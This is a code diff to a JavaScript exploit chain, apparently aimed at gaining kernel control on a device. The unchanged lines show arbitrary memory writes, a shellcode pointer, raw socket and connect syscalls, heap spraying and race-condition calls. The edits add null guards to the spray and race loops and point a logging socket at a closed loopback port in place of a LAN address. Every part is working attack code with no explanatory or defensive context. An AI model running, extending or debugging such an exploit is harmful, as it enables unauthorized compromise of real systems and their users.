@@ -895,6 +895,7 @@ function run(){
                     var targetParity=-1;
                     for(var ci=0;ci<calls.length;ci++){
                       var call=calls[ci];
+                      if(!call) continue;
                       if(targetParity>=0 && ((insts.length&1)!==targetParity)) insts.push(G.XOR);
                       for(var ai=0;ai<call.args.length;ai++){ insts.push(ag[ai]); insts.push(call.args[ai]); }
                       if(targetParity<0) targetParity=insts.length&1;
@@ -1078,8 +1079,9 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
-                  RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
+                  // Closed loopback port 127.0.0.1:1: connect() fails at once instead of hanging on a LAN timeout.
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
+                  RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
@@ -1175,7 +1177,7 @@ function run(){
                     for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115; sw++){ if(sprayCalls[sw]) raceCalls.push(sprayCalls[sw]); }
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
